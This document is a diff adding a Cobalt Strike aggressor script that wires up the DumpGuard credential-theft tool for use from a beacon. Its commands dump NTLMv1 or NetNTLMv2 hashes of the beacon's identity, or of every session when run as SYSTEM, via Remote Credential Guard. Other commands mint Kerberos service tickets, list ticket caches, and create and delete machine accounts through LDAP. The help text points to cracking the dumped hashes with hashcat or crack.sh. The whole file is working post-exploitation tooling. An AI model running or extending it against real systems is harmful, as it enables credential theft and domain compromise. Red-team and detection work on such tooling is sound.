@@ -1,0 +1,316 @@
+# dumpguard.cna - Cobalt Strike aggressor script for the DumpGuard BOF
+#
+# Expects the compiled BOF at build/dumpguard.x64.o relative to this script
+# (make clean && make). Havoc usage is unchanged; this script is only for CS.
+#
+# Commands:
+#   dumpguard [domain] <username> <password> [spn] [rainbow] [keywords]
+#   dumpguard-triage
+#   dumpguard-addcomputer [name] [domain] [ldap] [dc:<hostname>]
+
+# ===================================================================
+# Helper: arch check. "-isx64" is unreliable across CS builds, so ask
+# the beacon metadata directly instead.
+# ===================================================================
+sub isx64b {
+    local('$arch');
+    $arch = lc(beacon_info($1, "arch"));
+    if ($arch eq "x64") {
+        return true;
+    }
+    return false;
+}
+
+# ===================================================================
+# Helpers: argument handling.
+# CS aliases receive arguments ALREADY SPLIT on whitespace as $2, $3, ...
+# (double quotes group); $0 holds the full unparsed command line. So
+# split(" ", $2) only ever sees the FIRST token - callers must pass the
+# numbered vars individually. (Proven idiom per lsawhisper's
+# iff($2, $2, ...), iff($3, ...) style.)
+# ===================================================================
+sub dgb_argcount {
+    # $1 = array of tokens
+    local('$n $tok');
+    $n = 0;
+    foreach $tok ($1) {
+        if ($tok ne $null && strlen("$tok") > 0) {
+            $n++;
+        }
+    }
+    return $n;
+}
+
+sub dgb_joinargs {
+    # $1 = mode keyword ("" for the dump flow), $2 = array of alias tokens.
+    # The BOF treats token[0] as the FIRST REAL ARGUMENT - the "x" dummy
+    # exists only because Havoc's inline-execute eats a token before the BOF
+    # sees the buffer. CS's beacon_inline_execute eats nothing, so we must
+    # NOT prepend a dummy here.
+    local('$out $tok');
+    $out = $1;
+    foreach $tok ($2) {
+        if ($tok ne $null && strlen("$tok") > 0) {
+            if (strlen($out) > 0) {
+                $out = $out . " " . $tok;
+            } else {
+                $out = $tok;
+            }
+        }
+    }
+    return $out;
+}
+
+# ===================================================================
+# Helper: read BOF file bytes (beacon_inline_execute wants raw bytes)
+# ===================================================================
+sub readbof {
+    local('$handle $data $path');
+    $path = script_resource("build/dumpguard.x64.o");
+    $handle = openf($path);
+    $data = readb($handle, -1);
+    closef($handle);
+    if (strlen($data) == 0) {
+        berror($1, "Could not read BOF file: " . $path . " (run 'make' first?)");
+    }
+    return $data;
+}
+
+# ===================================================================
+# dumpguard - RCG NTLMv1 extraction
+# ===================================================================
+beacon_command_register(
+    "dumpguard",
+    "Extract the NTLMv1 hash of the user the beacon runs as, via Remote Credential Guard",
+    "Synopsis: dumpguard [domain] <username> <password> [spn] [rainbow] [ntlmv2] [all] [luid:0x...] [legacyasreq] [kerbtgs tgs:<svc/host> [tgsdomain:<domain>]] [kdc:<host>] [aes128:<32hex> | aes256:<64hex>]\n\n" .
+    "Minimal form: dumpguard <username> <password> [kerbtgs tgs:...] - the\n" .
+    "domain defaults to the current token's DNS domain.\n\n" .
+    "IMPORTANT - self model: this dumps the NTLMv1 hash of WHOEVER THE BEACON\n" .
+    "PROCESS RUNS AS, not the account you pass below. To dump a specific user,\n" .
+    "get into that user's context first (steal_token / make_token / inject),\n" .
+    "then run this command.\n\n" .
+    "The domain/username/password are for an SPN-enabled account YOU control\n" .
+    "(e.g. a machine account you created with an SPN added via krbrelayx).\n" .
+    "They are only used to authenticate to the KDC and establish the RCG\n" .
+    "session. Works with Credential Guard enabled; no admin needed.\n\n" .
+    "  domain    - optional: target domain (default: current token's DNS domain)\n" .
+    "  username  - your SPN-enabled account (e.g. EVIL_COMPUTER\$)\n" .
+    "  password  - password for that account\n" .
+    "  spn       - optional; defaults to HOST/<hostname> for machine accounts\n" .
+    "  rainbow   - optional: use the classic 1122334455667788 challenge\n" .
+    "              (free crack via crack.sh) instead of a random per-run one\n" .
+    "  ntlmv2    - optional: extract a NetNTLMv2 (hashcat 5600) response\n" .
+    "              instead of NTLMv1 (rainbow is v1-only)\n" .
+    "  all       - optional: dump every unique domain identity on the box\n" .
+    "              (impersonation loop; SYSTEM-only - foreign token DACLs\n" .
+    "              grant admin query-only, non-SYSTEM is rejected outright)\n" .
+    "  luid:0x...- optional: dump only the logon session with this LUID (hex,\n" .
+    "              0x optional; LUIDs from dumpguard-triage). Implies the\n" .
+    "              impersonation loop. Foreign tokens need SYSTEM\n" .
+    "  legacyasreq - optional: emit the minimal legacy AS-REQ shape instead\n" .
+    "              of the native-shaped one (A/B detection testing)\n" .
+    "  kerbtgs   - optional: mint a service ticket (kirbi, base64) for an\n" .
+    "              arbitrary SPN via the CredIso Kerberos interface.\n" .
+    "              REQUIRES tgs:<svc/host> (e.g. tgs:cifs/dc01.domain.local)\n" .
+    "  tgsdomain:<domain> - optional: realm for the TGS-REQ (default: the\n" .
+    "              caller's DNS domain)\n" .
+    "  kdc:<host> - optional: explicit KDC target (default: DsGetDcName on\n" .
+    "              the target domain, then LOGONSERVER fallback)\n\n" .
+    "Key material (replaces <password> with the account's precomputed key):\n" .
+    "  aes128:<32hex> / aes256:<64hex> - precomputed AES keys (e.g. from\n" .
+    "              DCSync); skip string2key, everything works as with a\n" .
+    "              plaintext password. With a key given, the password\n" .
+    "              positional is dropped: [domain] <user> [spn]\n\n" .
+    "Output is a hashcat-compatible NTLMv1 line (mode 5500)."
+);
+
+alias dumpguard {
+    local('$data $args $argstr $tokens $ntokens');
+
+    if (!isx64b($1)) {
+        berror($1, "dumpguard: BOF is x64-only, beacon arch is '" . beacon_info($1, "arch") . "'");
+        return;
+    }
+
+    # CS split the args into $2, $3, ... - assemble them individually
+    # (16 slots: 4 positionals + every documented keyword fits)
+    $tokens = @($2, $3, $4, $5, $6, $7, $8, $9, $10, $11, $12, $13, $14, $15, $16);
+    $ntokens = dgb_argcount($tokens);
+    if ($ntokens < 2) {
+        berror($1, "usage: dumpguard [domain] <username> <password> [spn] [rainbow] (got " . $ntokens . " token(s), raw: '" . $0 . "')");
+        return;
+    }
+
+    # pack the args as one "z" string (no dummy token on the CS path)
+    $argstr = dgb_joinargs("", $tokens);
+    $args = bof_pack($1, "z", $argstr);
+
+    $data = readbof($1);
+    if (strlen($data) == 0) {
+        return;
+    }
+
+    #banner reflects the mode keywords actually present
+    local('$mode $ntlmv2 $allMode $kerbtgs $tgsSpn $luid $t $acct');
+    $ntlmv2 = false;
+    $allMode = false;
+    $kerbtgs = false;
+    $tgsSpn = "";
+    $luid = "";
+    foreach $t ($tokens) {
+        if ($t ne $null && lc("$t") eq "ntlmv2") { $ntlmv2 = true; }
+        if ($t ne $null && lc("$t") eq "all") { $allMode = true; }
+        if ($t ne $null && lc("$t") eq "kerbtgs") { $kerbtgs = true; }
+        if ($t ne $null && startswith(lc("$t"), "tgs:")) { $tgsSpn = $t; }
+        if ($t ne $null && startswith(lc("$t"), "luid:")) { $luid = $t; }
+    }
+    $mode = "NTLMv1";
+    if ($ntlmv2) { $mode = "NetNTLMv2"; }
+    if ($kerbtgs) {
+        $mode = "kerbtgs";
+        if (strlen($tgsSpn) > 0) { $mode = $mode . " -> " . substr($tgsSpn, 4); }
+    }
+    if ($allMode) { $mode = $mode . " [all identities]"; }
+    if (strlen($luid) > 0) { $mode = $mode . " [" . $luid . "]"; }
+
+    #2-token minimal form: tokens[0] is the user (never print tokens[1] - it's
+    #the password); 3+ token form: tokens[0]\tokens[1] = domain\user
+    $acct = $tokens[0];
+    if ($ntokens >= 3) { $acct = $tokens[0] . "\\" . $tokens[1]; }
+
+    btask($1, "DumpGuard RCG " . $mode . " extraction (auth account " . $acct . ")");
+    bprint($1, "[*] DumpGuard " . $mode . " extraction running (dumps the identity this beacon runs as)...");
+    beacon_inline_execute($1, $data, "go", $args);
+}
+
+# ===================================================================
+# dumpguard-triage - kerberos ticket cache listing
+# ===================================================================
+beacon_command_register(
+    "dumpguard-triage",
+    "List logon sessions and Kerberos ticket caches (no extraction)",
+    "Synopsis: dumpguard-triage\n\n" .
+    "Pure Kerberos cache query via the LSA Kerberos package - works with\n" .
+    "Credential Guard enabled and needs no credentials.\n\n" .
+    "SeTcbPrivilege is checked on the beacon token and reported honestly.\n\n" .
+    "  With SeTcbPrivilege (SYSTEM): full session details + ticket caches\n" .
+    "  for all logon sessions.\n" .
+    "  Without SeTcbPrivilege: full triage of the current session, plus a\n" .
+    "  list of all other logon session LUIDs (enumeration itself works\n" .
+    "  unprivileged on current Windows builds, but session details and\n" .
+    "  foreign ticket caches are restricted)."
+);
+
+alias dumpguard-triage {
+    local('$data $args $argstr');
+
+    if (!isx64b($1)) {
+        berror($1, "dumpguard-triage: BOF is x64-only, beacon arch is '" . beacon_info($1, "arch") . "'");
+        return;
+    }
+
+    # args arrive pre-split as $2, $3, ... - reassemble individually
+    $argstr = dgb_joinargs("triage", @($2, $3, $4));
+    $args = bof_pack($1, "z", $argstr);
+
+    $data = readbof($1);
+    if (strlen($data) == 0) {
+        return;
+    }
+
+    btask($1, "DumpGuard ticket-cache triage");
+    bprint($1, "[*] DumpGuard triage running...");
+    beacon_inline_execute($1, $data, "go", $args);
+}
+
+
+# ===================================================================
+# dumpguard-addcomputer - create an SPN-enabled machine account
+# ===================================================================
+beacon_command_register(
+    "dumpguard-addcomputer",
+    "Create a machine account via LDAPS using the beacon's current token",
+    "Synopsis: dumpguard-addcomputer [name] [domain] [ldap] [dc:<hostname>]\n\n" .
+    "Creates an SPN-enabled machine account in-place over LDAPS (636),\n" .
+    "authenticated with the beacon's current token (GSS-SPNEGO) - no creds\n" .
+    "needed, no SOCKS proxy required. This produces the SPN-enabled account\n" .
+    "that the dumpguard command needs.\n\n" .
+    "  name    - optional computer name (default: 11 random alphanumeric chars)\n" .
+    "  domain  - optional FQDN (default: current token's DNS domain)\n" .
+    "  ldap    - optional keyword: use plain LDAP on 389 instead of LDAPS.\n" .
+    "            The GSS-SPNEGO SASL bind signs+seals the session, which AD\n" .
+    "            accepts for password sets (not a cleartext downgrade).\n" .
+    "            (Also the automatic fallback when LDAPS is unreachable.)\n" .
+    "  dc:<hostname> - optional: target this DC explicitly. Default is the\n" .
+    "            DC locator (DsGetDcName), falling back to the domain FQDN.\n\n" .
+    "Requires: a domain user token in this process, machine account quota\n" .
+    "> 0 (default 10), and LDAPS or LDAP reachable on a DC.\n" .
+    "Prints a ready-to-paste dumpguard command on success."
+);
+
+alias dumpguard-addcomputer {
+    local('$data $args $argstr');
+
+    if (!isx64b($1)) {
+        berror($1, "dumpguard-addcomputer: BOF is x64-only, beacon arch is '" . beacon_info($1, "arch") . "'");
+        return;
+    }
+
+    # args arrive pre-split as $2, $3, ... - reassemble individually
+    $argstr = dgb_joinargs("addcomputer", @($2, $3, $4, $5, $6));
+    $args = bof_pack($1, "z", $argstr);
+
+    $data = readbof($1);
+    if (strlen($data) == 0) {
+        return;
+    }
+
+    btask($1, "DumpGuard machine-account creation over LDAP(S)");
+    bprint($1, "[*] DumpGuard addcomputer running (authenticates as this beacon's token)...");
+    beacon_inline_execute($1, $data, "go", $args);
+}
+
+
+# ===================================================================
+# dumpguard-removecomputer - delete a machine account we created
+# ===================================================================
+beacon_command_register(
+    "dumpguard-removecomputer",
+    "Delete a machine account via LDAPS using the beacon's current token",
+    "Synopsis: dumpguard-removecomputer <name> [domain] [ldap] [dc:<hostname>]\n\n" .
+    "Deletes a machine account (e.g. one created with dumpguard-addcomputer)\n" .
+    "over LDAPS, authenticated with the beacon's current token (GSS-SPNEGO).\n" .
+    "The name is accepted with or without the trailing '\$'. The account is\n" .
+    "resolved by sAMAccountName; its DN, whenCreated, dNSHostName, SPNs and\n" .
+    "msDS-SupportedEncryptionTypes are printed BEFORE deletion. Only objects\n" .
+    "whose objectClass includes 'computer' are ever deleted.\n\n" .
+    "  name    - computer name to delete (required)\n" .
+    "  domain  - optional FQDN (default: current token's DNS domain)\n" .
+    "  ldap    - optional keyword: use plain LDAP on 389 instead of LDAPS\n" .
+    "  dc:<hostname> - optional: target this DC explicitly\n\n" .
+    "Note: deletion leaves a standard AD tombstone and a DC security-log\n" .
+    "delete event - this is hygiene, not anti-forensics.\n" .
+    "Requires: a domain user token with delete rights on the object."
+);
+
+alias dumpguard-removecomputer {
+    local('$data $args $argstr');
+
+    if (!isx64b($1)) {
+        berror($1, "dumpguard-removecomputer: BOF is x64-only, beacon arch is '" . beacon_info($1, "arch") . "'");
+        return;
+    }
+
+    # args arrive pre-split as $2, $3, ... - reassemble individually
+    $argstr = dgb_joinargs("removecomputer", @($2, $3, $4, $5, $6));
+    $args = bof_pack($1, "z", $argstr);
+
+    $data = readbof($1);
+    if (strlen($data) == 0) {
+        return;
+    }
+
+    btask($1, "DumpGuard machine-account removal over LDAP(S)");
+    bprint($1, "[*] DumpGuard removecomputer running (authenticates as this beacon's token)...");
+    beacon_inline_execute($1, $data, "go", $args);
+}
